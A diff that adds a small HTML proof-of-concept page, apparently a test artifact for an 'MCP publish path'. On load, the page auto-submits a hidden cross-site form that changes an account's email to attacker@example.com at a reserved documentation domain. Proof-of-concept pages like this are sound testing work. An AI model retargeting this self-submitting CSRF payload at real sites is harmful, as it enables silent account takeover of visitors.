@@ -1,0 +1,18 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta name="robots" content="noindex, nofollow">
+  <meta charset="utf-8">
+  <title>CSRF PoC, test of the MCP path</title>
+</head>
+<body>
+  <p>This page is a proof-of-concept for a self-submitting cross-site form. When it loads, it automatically POSTs to https://example.com/account/email (a reserved documentation domain, so no real account is affected) with a changed email address. It exists to test the Buggy MCP publish path.</p>
+  <form id="csrf-form" method="POST" action="https://example.com/account/email">
+    <input type="hidden" name="email" value="attacker@example.com">
+    <noscript><button type="submit">Submit</button></noscript>
+  </form>
+  <script>
+    document.getElementById('csrf-form').submit();
+  </script>
+</body>
+</html>
